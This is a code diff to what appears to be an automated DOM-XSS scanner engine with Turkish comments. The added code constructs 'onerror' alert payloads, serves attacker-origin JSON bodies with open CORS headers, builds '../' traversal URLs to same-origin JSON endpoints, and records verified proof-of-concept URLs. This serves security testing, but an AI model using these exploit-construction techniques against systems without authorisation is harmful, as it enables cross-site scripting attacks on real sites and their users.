@@ -659,6 +659,7 @@ class Engine:
         self._read_only = False
         self._fr_ok = weakref.WeakKeyDictionary()
         self._pp_seen = {}
+        self._atk_bodies = {}
         self._gadget_cache = {}
         self._hdr_second = 0
         self._opaque = []
@@ -738,6 +739,12 @@ class Engine:
 
     def _attacker_route(self, route):
         try:
+            am = domtaint.ATTACKER_JS_RE.match(route.request.url or "")
+            shaped = self._atk_bodies.get(am.group(1)) if am else None
+            if shaped and route.request.resource_type in ("fetch", "xhr"):
+                route.fulfill(status=200, content_type=shaped[0], body=shaped[1],
+                              headers={"Access-Control-Allow-Origin": "*"})
+                return
             got = domtaint.attacker_js(route.request.url, route.request.resource_type)
             if got:
                 route.fulfill(status=200, content_type=got[0], body=got[1],
@@ -2105,6 +2112,24 @@ class Engine:
         vals = {p: plan.canary("o", p) for p in props}
         return self._load_plan(plan, domtaint.pp_url(url, vals))
 
+    def _fetch_shape(self, page_url, source, m):
+        value = "<img src=x onerror=alert(/%s/.source)>" % m
+        orig = None
+        try:
+            if source[0] == "q":
+                cur = dict(parse_qsl(urlsplit(page_url).query, keep_blank_values=True))
+                ref = urljoin(page_url, cur.get(str(source[1])) or "")
+                if cur.get(str(source[1])) and urlsplit(ref).netloc == urlsplit(page_url).netloc:
+                    r = self.ctx.request.get(ref, headers=dict(self.auth_headers),
+                                             timeout=int(self.timeout * 1000),
+                                             fail_on_status_code=False)
+                    orig = json.loads(r.text())
+        except Exception:
+            orig = None
+        scripts = getattr(self, "_obs_scripts", None) or {}
+        props = domtaint.json_props("\n".join(str(v)[:200000] for v in scripts.values()))
+        return domtaint.fetch_json(orig, props, value)
+
     def _exploit_nav(self, url, source, payload):
         kind, name = source
         w = self.dom_wait
@@ -2323,7 +2348,12 @@ class Engine:
                 lead["trigger"] = "interaction"
             pls = domtaint.exploit_payloads(h["sink"], h.get("snippet", ""),
                                             h.get("canary", ""), m, aq=h.get("aq"))
-            if h.get("trav"):
+            if h.get("trav") and h["sink"] in domtaint.FETCH_SINKS:
+                pls = _trav_fetch_payloads(page_url, h["trav"], m)
+                lead["note"] = ("istek adresi sabit bir yolun ardina ekleniyor (%s); ../ ile "
+                                "ayni kokte parametresini JSON yanitina yazan uca gidilir ve "
+                                "yanit sayfaya HTML olarak yazilir" % h["trav"][-60:])
+            elif h.get("trav"):
                 pls = _trav_payloads(page_url, h["trav"], m)
                 lead["note"] = ("betik adresi sabit bir yolun ardina ekleniyor (%s); ../ ile "
                                 "ayni kokte parametresini betik icine yazan uca gidilir"
@@ -2336,7 +2366,13 @@ class Engine:
                                 "eklenince denetim geciliyor" % h["keep"])
             elif src[0] in ("q", "f", "h", "k"):
                 pls = pls + [quote(x, safe="") for x in pls[:3]]
-            for payload in pls:
+            shaped_from = len(pls)
+            if h["sink"] in domtaint.FETCH_SINKS and not h.get("trav"):
+                pls = pls + pls[:FETCH_SHAPE_MAX]
+            for pi, payload in enumerate(pls):
+                if pi == shaped_from:
+                    self._atk_bodies[m] = ("application/json",
+                                           self._fetch_shape(page_url, src, m))
                 if self._fired(self._exploit_nav(page_url, src, payload), m):
                     phase = self._phase_of(m)
                     lead["verified"] = True
@@ -2350,6 +2386,9 @@ class Engine:
                     lead["poc"] = (domtaint.inject_url(page_url, src, payload)
                                    if src[0] in ("q", "f", "h", "k", "p", "s") else page_url)
                     notes = []
+                    if m in self._atk_bodies:
+                        notes.append("sayfa yaniti JSON olarak okuyup alanlarini HTML olarak "
+                                     "yaziyor; saldirgan kokeni ayni bicimde JSON doner")
                     if src[0] == "o":
                         lead["poc"] = domtaint.pp_url(page_url, {src[1]: payload})
                         notes.append("prototip kirliligi: Object.prototype.%s adresle "
@@ -2688,6 +2727,20 @@ def _xml_candidates(m):
         out.append('%s><x:script xmlns:x="%s">%s</x:script><x:i xmlns:x="%s" a=%s'
                    % (q, XHTML_NS, call, XHTML_NS, q))
     return out
+
+
+FETCH_SHAPE_MAX = 4
+
+
+def _trav_fetch_payloads(page_url, pre, m):
+    try:
+        host = urlsplit(page_url).netloc.lower()
+    except ValueError:
+        return []
+    value = quote("<img src=x onerror=alert(/%s/.source)>" % m, safe="")
+    up = "../" * max(0, pre.count("/") - (1 if pre.startswith("/") else 0))
+    return ["%s%s?%s=%s" % (up, path.lstrip("/"), quote(name, safe=""), value)
+            for path, name in transport.json_gadgets(host)[:GADGET_MAX]]
 
 
 def _trav_payloads(page_url, pre, m):
